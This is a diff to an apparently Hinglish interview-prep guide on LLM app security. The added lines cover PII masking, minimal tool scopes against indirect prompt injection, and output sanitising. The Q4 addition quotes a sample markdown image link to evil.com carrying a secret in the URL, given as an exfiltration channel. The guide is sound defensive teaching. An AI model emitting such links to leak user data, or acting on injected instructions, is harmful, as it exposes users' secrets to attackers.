@@ -229,16 +229,16 @@ validation, approval gates — layered.
 
 **Q2. LLM app me PII handling policy?**
 *Answer:* Minimisation + masking where possible, provider DPAs + residency, redacted
-logging, retention limits, per-tenant encryption/isolation, access audits.
+logging, retention limits, per-tenant encryption/isolation, access audits. PII masking LLM API call aur trace logging dono se pehle honi chahiye, aur tenant deletion request par caches + backups se cryptographic erasure trace honi chahiye.
 
 **Q3. Tool permissions ka design?**
 *Answer:* Class-based posture (read/write/destructive/external), allowlists, argument
-validation, approval gates for destructive, audit logs, rate limits, tenant scoping.
+validation, approval gates for destructive, audit logs, rate limits, tenant scoping. Indirect prompt injection blast radius limit karne ke liye har session ko sirf minimum required tool scope (never wildcard admin tokens) grant karna chahiye.
 
 **Q4. Output validation kyun zaroori hai model ke apne outputs pe?**
 *Answer:* Model nondeterministic + injectable hai — outputs untrusted artefacts.
 Schema validation + safety classifiers + policy checks before user-visible ya
-action-triggering use.
+action-triggering use. Untrusted markdown image links (`![img](https://evil.com?secret=...)`) exfiltration channel ban sakte hain, isliye UI rendering sanitizer aur citation verification critical hai.
 
 ## 17. Quick Revision
 
